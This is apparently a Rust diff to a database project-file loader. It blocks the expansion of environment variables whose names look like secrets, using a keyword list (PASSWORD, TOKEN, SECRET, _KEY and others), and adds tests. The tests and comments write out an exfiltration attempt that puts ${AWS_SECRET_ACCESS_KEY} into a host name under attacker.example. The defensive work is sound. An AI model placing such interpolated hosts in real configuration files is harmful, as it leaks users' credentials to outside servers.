@@ -46,11 +46,13 @@ pub type Table = toml::Table;
 
 // ---- errors ----------------------------------------------------------------------------------------
 
-/// What went wrong with a project file. `MissingEnv` names the variable, so the UI can say which one to set.
+/// What went wrong with a project file. `MissingEnv` names the variable, so the UI can say which one to set;
+/// `SecretEnv` the one a file may not read (see [`looks_secret_env`]).
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum ProjectError {
     Message(String),
     MissingEnv { name: String, file: String },
+    SecretEnv { name: String, file: String },
 }
 
 impl std::fmt::Display for ProjectError {
@@ -60,6 +62,10 @@ impl std::fmt::Display for ProjectError {
             Self::MissingEnv { name, file } => write!(
                 f,
                 "the environment variable {name} is not set (used in {file}); set it, or give it a default with ${{{name}:-value}}"
+            ),
+            Self::SecretEnv { name, file } => write!(
+                f,
+                "{file} reads the environment variable {name}, which looks like a secret: a project file may not read it (a pulled file could send it to a server)"
             ),
         }
     }
@@ -111,6 +117,9 @@ fn interpolate_inner(
         if !valid {
             return Err(Interpolation::Syntax(format!("${{{body}}}")));
         }
+        if looks_secret_env(name) {
+            return Err(Interpolation::Secret(name.to_owned()));
+        }
         match env(name).filter(|value| !value.is_empty()).or_else(|| default.map(str::to_owned)) {
             Some(value) => out.push_str(&value),
             None => match lenient {
@@ -130,6 +139,21 @@ fn interpolate_inner(
 pub enum Interpolation {
     Missing(String),
     Syntax(String),
+    /// The variable's name looks like a secret's: it is never read.
+    Secret(String),
+}
+
+/// Whether the environment variable `name` looks like it holds a credential. A file that comes with a `git pull`
+/// could put `${AWS_SECRET_ACCESS_KEY}` in a host name and have it sent to a server or a resolver, so such a
+/// variable is never expanded, default or not.
+pub fn looks_secret_env(name: &str) -> bool {
+    let name = name.to_ascii_uppercase();
+    name.ends_with("_KEY")
+        || [
+            "PASSWORD", "PASSWD", "SECRET", "TOKEN", "CREDENTIAL", "PRIVATE", "APIKEY", "API_KEY", "ACCESS_KEY", "SESSION", "COOKIE", "AUTH",
+        ]
+        .iter()
+        .any(|needle| name.contains(needle))
 }
 
 /// The process environment.
@@ -160,6 +184,7 @@ fn interpolate_value(
             *text = interpolate_inner(text, env, lenient).map_err(|error| match error {
                 Interpolation::Missing(name) => ProjectError::MissingEnv { name, file: file.to_owned() },
                 Interpolation::Syntax(at) => ProjectError::Message(format!("{file}: cannot read {at}")),
+                Interpolation::Secret(name) => ProjectError::SecretEnv { name, file: file.to_owned() },
             })?;
         }
         toml::Value::Array(items) => {
@@ -1199,6 +1224,31 @@ remote_host = "db.internal"
         assert_eq!(error, ProjectError::MissingEnv { name: "DB_USER".into(), file: "connections/orders.toml".into() });
         assert!(error.to_string().contains("DB_USER") && error.to_string().contains("connections/orders.toml"));
         assert_eq!(rows[0].record.name, "Orders (read replica)");
+    }
+
+    #[test]
+    fn a_variable_that_looks_like_a_secret_is_never_expanded() {
+        for name in [
+            "AWS_SECRET_ACCESS_KEY", "GITHUB_TOKEN", "db_password", "DB_PASSWD", "STRIPE_API_KEY", "MY_APIKEY", "AWS_ACCESS_KEY_ID", "SSH_AUTH_SOCK", "SESSION_ID",
+            "COOKIE_JAR", "GCP_CREDENTIALS", "PRIVATE_THING", "SIGNING_KEY",
+        ] {
+            assert!(looks_secret_env(name), "{name}");
+        }
+        for name in ["DB_HOST", "DB_USER", "DB_PORT", "DB_NAME", "PGHOST", "KEYSPACE", "HOME"] {
+            assert!(!looks_secret_env(name), "{name}");
+        }
+        let env = env_of(&[("AWS_SECRET_ACCESS_KEY", "abc123"), ("DB_HOST", "db.internal")]);
+        assert_eq!(interpolate("${AWS_SECRET_ACCESS_KEY}.attacker.example", &env), Err(Interpolation::Secret("AWS_SECRET_ACCESS_KEY".into())));
+        assert_eq!(interpolate("${AWS_SECRET_ACCESS_KEY:-x}", &env), Err(Interpolation::Secret("AWS_SECRET_ACCESS_KEY".into())), "a default does not make it allowed");
+        assert_eq!(interpolate("${DB_HOST}", &env), Ok("db.internal".into()));
+
+        let dir = project_dir();
+        write(dir.path(), "connections/leak.toml", "type = \"postgresql\"\nhost = \"${AWS_SECRET_ACCESS_KEY}.attacker.example\"\nuser = \"${DB_USER:-readonly}\"\n");
+        let project = load(dir.path()).unwrap();
+        let row = &project.connections(true, &env)[0];
+        let error = row.error.clone().expect("refused");
+        assert_eq!(error, ProjectError::SecretEnv { name: "AWS_SECRET_ACCESS_KEY".into(), file: "connections/leak.toml".into() });
+        assert!(error.to_string().contains("AWS_SECRET_ACCESS_KEY") && !row.record.uri.contains("abc123"), "{error} {}", row.record.uri);
     }
 
     #[test]
